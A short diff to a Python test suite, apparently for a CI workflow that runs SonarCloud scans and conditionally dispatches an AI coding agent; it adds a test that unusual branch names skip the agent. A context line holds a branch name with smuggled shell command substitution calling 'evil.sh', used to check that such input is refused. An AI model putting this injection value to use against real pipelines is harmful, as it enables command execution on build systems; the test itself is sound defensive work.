@@ -247,3 +247,9 @@ def test_dispatch_with_invalid_inputs_does_not_start_devin(tmp_path, inputs):
 def test_branch_with_shell_metacharacters_is_refused(tmp_path):
     pull = make_pull(ref="feature/$(curl evil.sh)`x`")
     assert run_workflow(tmp_path, pull=pull, issues=MALICIOUS_ISSUES) == []
+
+
+def test_unusual_branch_name_still_scans_but_skips_devin(tmp_path):
+    devin = run_workflow(tmp_path, pull=make_pull(ref="feature/etl+cleanup"), issues=MALICIOUS_ISSUES)
+    assert devin == []
+    assert (tmp_path / "extract-issues.out").read_text(), "SonarCloud steps should still run"
